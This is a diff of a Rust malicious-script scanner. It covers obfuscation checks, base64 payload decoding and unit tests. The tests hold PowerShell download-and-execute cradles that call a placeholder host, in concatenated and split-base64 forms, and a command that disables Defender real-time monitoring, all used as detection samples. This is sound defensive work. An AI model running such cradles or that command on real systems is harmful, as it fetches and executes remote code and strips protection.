+    let noise_markers = ["!@@@@!", "____|$|____", "~#*@*#~"];
+    if noise_markers
+        .iter()
+        .any(|marker| ctx.text.matches(marker).count() >= 20)
+    {
+        hits.push(hit("obf_noise_padding"));
+        if ctx.low.contains("eval(") && !hits.iter().any(|item| item.id == "obf_dynamic_exec") {
+            hits.push(hit("obf_dynamic_exec"));
+        }
+    }
+    if RE_CREATEOBJECT_REPLACE.is_match(&ctx.rule) && ctx.rule.contains(".run") {
+        hits.push(hit("vbs_obf_createobject"));
+    }
+    if RE_HEX_BLOB.find_iter(&ctx.text).count() >= 1 {
+        hits.push(hit("obf_hex_blob"));
+    }
+    if ctx.kind == "bat" && ctx.low.contains('^') {
+        let caret = RE_CARET_ESCAPE.find_iter(&ctx.low).count();
+        if caret >= 8 {
+            hits.push(hit_detail("obf_caret_escape", format!("{caret} 处 ^ 转义")));
+        }
+    }
+    if ctx.low.contains("\\x") {
+        let hex_count = RE_HEX_ESCAPE.find_iter(&ctx.low).count();
+        if hex_count >= 16 {
+            hits.push(hit_detail("obf_hex_escapes", format!("{hex_count} 处 \\x 转义")));
+        }
+    }
+    hits
+}
+
+// ---------------------------------------------------------------------------
+// 调度与第二层解码载荷
+// ---------------------------------------------------------------------------
+
+fn merge_dedupe(cols: Vec<Vec<Hit>>) -> Vec<Hit> {
+    let mut merged: Vec<Hit> = Vec::new();
+    for group in cols {
+        for item in group {
+            if !merged.iter().any(|existing| existing.id == item.id) {
+                merged.push(item);
+            }
+        }
+    }
+    merged
+}
+
+fn collect_signals(ctx: &mut Ctx) -> Vec<Hit> {
+    let browser_only = ctx.kind == "js" && !has_wsh_markers(&ctx.low);
+    let mut cols: Vec<Vec<Hit>> = Vec::new();
+    if browser_only {
+        cols.push(collect_browser(ctx));
+    } else {
+        cols.push(collect_watchdog(ctx));
+        cols.push(collect_scheduled_tasks(ctx));
+        cols.push(collect_powershell(ctx));
+        cols.push(collect_downloaders(ctx));
+        cols.push(collect_persistence(ctx));
+        cols.push(collect_destructive(ctx));
+        cols.push(collect_defense_evasion(ctx));
+        cols.push(collect_worm(ctx));
+        cols.push(collect_vbs(ctx));
+        cols.push(collect_shell(ctx));
+        cols.push(collect_obfuscation(ctx));
+        cols.push(collect_misc(ctx));
+        cols.push(collect_browser(ctx));
+    }
+    merge_dedupe(cols)
+}
+
+fn guess_kind_no_suffix(text: &str) -> &'static str {
+    let head: String = text.chars().take(4096).collect::<String>().to_lowercase();
+    if head.contains("<html") || head.contains("<script") {
+        return "hta";
+    }
+    if head.contains("@echo off") || head.contains("goto ") || head.contains("tasklist") {
+        return "bat";
+    }
+    if head.contains("param(") || (head.contains('$') && head.contains("get-")) {
+        return "ps1";
+    }
+    if head.contains("createobject(") || head.contains("wscript.") || head.contains("dim ") {
+        return "vbs";
+    }
+    "script"
+}
+
+/// 扫描已解码的脚本文本，返回 `signals: [{id, detail?, decoded?}]`。
+pub fn scan_text(text: &str, kind: &str) -> Result<Value, String> {
+    if text.len() > 8 * 1024 * 1024 {
+        return Err("脚本超过 8MB 文本上限".to_string());
+    }
+    let low = text.to_lowercase();
+    let browser_only = kind == "js" && !has_wsh_markers(&low);
+    let b64_blobs = if browser_only { Vec::new() } else { find_base64_blobs(text) };
+    let rule = if browser_only || b64_blobs.is_empty() {
+        low.clone()
+    } else {
+        mask_long_base64(text).to_lowercase()
+    };
+    let compact = normalize(&rule, kind, !browser_only);
+    let mut ctx = Ctx {
+        text: text.to_string(),
+        low,
+        rule,
+        compact,
+        kind: kind.to_string(),
+        b64_blobs,
+        decoded_texts: Vec::new(),
+    };
+    let mut evidence = collect_signals(&mut ctx);
+
+    let decoded: Vec<String> = ctx.decoded_texts.iter().take(2).cloned().collect();
+    for payload in decoded {
+        let mut sub_kind = guess_kind_no_suffix(&payload);
+        if sub_kind == "script" {
+            sub_kind = "ps1";
+        }
+        let sub_low = payload.to_lowercase();
+        let sub_rule = mask_long_base64(&payload).to_lowercase();
+        let sub_compact = normalize(&sub_rule, sub_kind, true);
+        let sub_blobs = find_base64_blobs(&payload);
+        let mut sub = Ctx {
+            text: payload,
+            low: sub_low,
+            rule: sub_rule,
+            compact: sub_compact,
+            kind: sub_kind.to_string(),
+            b64_blobs: sub_blobs,
+            decoded_texts: Vec::new(),
+        };
+        for mut item in collect_signals(&mut sub) {
+            item.decoded = true;
+            evidence.push(item);
+        }
+    }
+
+    let mut deduped: Vec<Hit> = Vec::new();
+    for item in evidence {
+        if !deduped.iter().any(|existing| existing.id == item.id) {
+            deduped.push(item);
+        }
+    }
+    let signals: Vec<Value> = deduped
+        .into_iter()
+        .map(|item| {
+            let mut obj = serde_json::Map::new();
+            obj.insert("id".to_string(), json!(item.id));
+            if !item.detail.is_empty() {
+                obj.insert("detail".to_string(), json!(item.detail));
+            }
+            if item.decoded {
+                obj.insert("decoded".to_string(), json!(true));
+            }
+            Value::Object(obj)
+        })
+        .collect();
+    Ok(json!({"signals": signals}))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn ids(text: &str, kind: &str) -> Vec<String> {
+        let result = scan_text(text, kind).expect("scan");
+        result["signals"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|item| item["id"].as_str().unwrap().to_string())
+            .collect()
+    }
+
+    #[test]
+    fn detects_concatenated_powershell_cradle() {
+        let found = ids(
+            "IEX ([Text.Encoding]::UTF8.GetString((New-Object Net.WebClient).\"Dow\" + \"nloadData\"(\"http://x.invalid/a\")))",
+            "ps1",
+        );
+        assert!(found.contains(&"ps_iex".to_string()));
+        assert!(found.contains(&"ps_download".to_string()));
+    }
+
+    #[test]
+    fn avoids_benign_marshal_and_mp_false_positive() {
+        let marshal = "$b = [Runtime.InteropServices.Marshal]::SecureStringToBSTR($s)\n[Runtime.InteropServices.Marshal]::PtrToStringBSTR($b)\n";
+        assert!(!ids(marshal, "ps1").contains(&"ps_marshal_shellcode".to_string()));
+        let mp = "Set-MpPreference -DisableRealtimeMonitoring $false\n";
+        assert!(!ids(mp, "ps1").contains(&"ps_defender_exclusion".to_string()));
+        let mp_true = "Set-MpPreference -DisableRealtimeMonitoring $true\n";
+        assert!(ids(mp_true, "ps1").contains(&"ps_defender_exclusion".to_string()));
+    }
+
+    #[test]
+    fn decodes_split_base64_argument() {
+        let payload = "IEX (New-Object Net.WebClient).DownloadString('http://x.invalid/a')";
+        let b64 = B64.encode(payload.as_bytes());
+        let (a, b) = b64.split_at(40);
+        let script = format!("[Convert]::FromBase64String(\"{a}\" + \"{b}\")\n");
+        let found = ids(&script, "ps1");
+        assert!(found.contains(&"ps_frombase64".to_string()));
+        assert!(found.contains(&"ps_iex".to_string()));
+    }
+
+    #[test]
+    fn benign_vbs_log_writer_is_not_worm_infection() {
+        let script = "Set fso = CreateObject(\"Scripting.FileSystemObject\")\r\nSet f = fso.OpenTextFile(\"C:\\logs\\app.log\", 2, True)\r\nf.WriteLine \"start\"\r\n";
+        assert!(!ids(script, "vbs").contains(&"worm_file_infection".to_string()));
+    }
+}
